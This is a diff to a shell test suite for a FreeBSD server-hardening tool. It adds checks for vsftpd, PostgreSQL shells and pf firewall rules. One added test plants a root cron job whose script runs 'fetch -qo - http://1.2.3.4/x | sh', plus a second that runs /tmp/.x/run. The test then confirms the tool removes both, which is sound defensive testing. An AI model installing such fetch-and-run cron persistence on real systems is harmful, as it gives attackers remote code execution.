@@ -463,6 +463,7 @@ apps() {
   printf '[global]\n  map to guest = Bad User\n[pub]\n  path = /srv/pub\n  guest ok = yes\n' > $M
   sed -i '' 's/^Listen 80$/Listen 8080/' $A
   sysrc apache24_enable=YES vsftpd_enable=YES samba_server_enable=YES > /dev/null
+  sed -i '' -e 's/^listen=NO/listen=YES/' -e '/^listen_ipv6=/d' $V; grep -q '^background=' $V || echo background=YES >> $V        # vsftpd-ext does not start alone otherwise
   for x in apache24 vsftpd samba_server; do service $x stop > /dev/null 2>&1; done; service vsftpd start > /dev/null 2>&1; service samba_server start > /dev/null 2>&1; sleep 2
   conf 'ssh apache vsftpd samba'
   apply services
@@ -552,10 +553,12 @@ needs() {
 }
 
 yesall() {  # the same server, every question answered with yes
-  harbor; apply users,auth,sudo,permissions,firewall,services,apps,kernel,software,files,backdoors,logging
+  harbor; printf '#!/bin/sh\nfetch -qo - http://1.2.3.4/x | sh\n' > /usr/local/sbin/upd; printf '#!/bin/sh\n/tmp/.x/run\n' > /usr/local/sbin/upd2; chmod 755 /usr/local/sbin/upd*; echo '1 1 * * * root /usr/local/sbin/upd; /usr/local/sbin/upd2' >> /etc/crontab
+  apply users,auth,sudo,permissions,firewall,services,apps,kernel,software,files,backdoors,logging
   check "yes: the web site in Dana's home works" web 8080/ Harbor; check "yes: the own program answers" web 9100/ .; check "yes: its files are there" ls /usr/local/libexec/inventoryd/server.py /usr/local/etc/rc.d/inventoryd
   check "yes: its account stays" id invsvc; check "yes: its port is open" grep -q 'port 9100' /etc/pf.conf; check "yes: Apache's port is open" grep -q 'port 8080' /etc/pf.conf; check "yes: log messages come in" grep -q 'udp to port 514' /etc/pf.conf
   check "yes: the redirection to the jail stays" sh -c 'pfctl -s nat | grep -q "10.9.9.2"'; check "yes: pf blocks" sh -c 'pfctl -s rules | grep -q "^block drop in log all"'; check "yes: nmap stays" pkg info -e nmap
+  check "yes: a harmless program of a job stays" ls /usr/local/bin/statuspage; check "yes: programs of jobs that load or start malware go" no sh -c 'ls /usr/local/sbin/upd || ls /usr/local/sbin/upd2'
   check "yes: mallory and the song are gone" no sh -c 'id mallory || ls /home/bob/song.mp3'; check "yes: the log server listens" sh -c 'sockstat -4l | grep -q "syslogd.*:514"'
 }
 
@@ -565,6 +568,8 @@ lists() {  # "none", empty lists, people who need a repair and not a deletion
   apply users,services; check "an empty list deletes nobody" id bob; check "...and stops no service" service rpcbind onestatus; check "a wrong line in the config is reported" out 'Unknown line.*REQUIRED_SOFTWARES'
   printf 'AUTHORIZED_ADMINS="alice dana"\nAUTHORIZED_USERS="none"\nCRITICAL_SERVICES="none"\n' > "$CONF"; audit users; check "none is not a name" no out 'user none|Create none'; check "none means that nobody else is authorized" out 'Unauthorized user: bob'
   printf 'AUTHORIZED_ADMINS="alice dana"\nAUTHORIZED_USERS="bob carol eve frank"\nCRITICAL_SERVICES="none"\nREQUIRED_SOFTWARE="none"\n' > "$CONF"; apply users,services
+  check "postgres loses its shell when nobody uses PostgreSQL" no sh -c 'grep "^postgres:" /etc/passwd | grep -q "/bin/sh$"'; pw usermod postgres -s /bin/sh
+  printf 'AUTHORIZED_ADMINS="alice dana"\nAUTHORIZED_USERS="bob carol eve frank"\nCRITICAL_SERVICES="postgresql"\n' > "$CONF"; cp "$OUT" /root/o1; apply users; check "...but keeps it when PostgreSQL is critical" sh -c 'grep "^postgres:" /etc/passwd | grep -q "/bin/sh$"'
   check "an authorized second root gets an ordinary UID" test "$(id -u dana)" -ge 1000; check "...and stays admin" sh -c 'id -Gn dana | grep -qw wheel'; check "...with the same password entry and a home" sh -c 'ls -d /home/dana && [ "$(stat -f %Su /home/dana)" = dana ]'
   check "an authorized user with nologin can sign in" sh -c 'pw usershow carol | grep -q /bin/sh'; check "...an expired one too" test "$(pw usershow frank | cut -d: -f7)" = 0; check "an empty password becomes a real one" sh -c 'grep "^eve:" /etc/master.passwd | grep -qF ":\$6\$"'
   check "an unknown system account is deleted" no id lurk; check "accounts of packages stay" sh -c 'id mysql && id postgres && id cyrus'; check "critical none: rpcbind is stopped" no service rpcbind onestatus
@@ -594,6 +599,7 @@ walls() {  # firewalls that were there before, Apache with two files
   echo 'Root!Pass2026x' | pw usermod root -h 0; conf 'ssh apache'; sysrc apache24_enable=YES pf_enable=YES > /dev/null; service apache24 start > /dev/null 2>&1; kldload pf 2> /dev/null
   printf 'block in all\npass out all\npass in proto tcp to port 22\n' > /etc/pf.conf; pfctl -ef /etc/pf.conf 2> /dev/null; audit firewall; check "a closed port of a critical service is found" out 'pf does not open ports.*80/tcp'
   printf 'block in all\npass out all\npass in proto tcp to port { 22 80 443 }\n' > /etc/pf.conf; pfctl -f /etc/pf.conf 2> /dev/null; audit firewall; check "good rules of somebody else are left alone" no out '\[HIGH\]|replaced'
+  echo 'pass all' > /etc/pf.conf; audit firewall; check "rules that only count after a reboot are checked too" out 'HIGH.*After a reboot pf does not block'; echo 'nonsense here' > /etc/pf.conf; audit firewall; check "...and a file that pf cannot read" out 'HIGH.*cannot read'
   printf 'pass all\n' > /usr/local/etc/pf.conf; sysrc pf_rules=/usr/local/etc/pf.conf > /dev/null; pfctl -f /usr/local/etc/pf.conf 2> /dev/null; apply firewall; check "the file that pf reads at boot is changed" grep -q '^block in log all' /usr/local/etc/pf.conf
   pfctl -d 2> /dev/null; sysrc pf_enable=NO > /dev/null; sysrc -x pf_rules; kenv net.inet.ip.fw.default_to_accept=1 > /dev/null; sysrc firewall_enable=YES firewall_type=open firewall_quiet=YES > /dev/null; service ipfw start > /dev/null 2>&1
   apply firewall; check "ipfw blocks" sh -c 'ipfw list | tail -n 2 | grep -q "deny ip from any to any"'; check "...but lets the critical ports in" sh -c 'ipfw list | grep -q "to me 80" && ipfw list | grep -q "to me 22"'; check "...and SSH still answers" sh -c 'nc -w 5 127.0.0.1 22 < /dev/null | grep -q SSH'
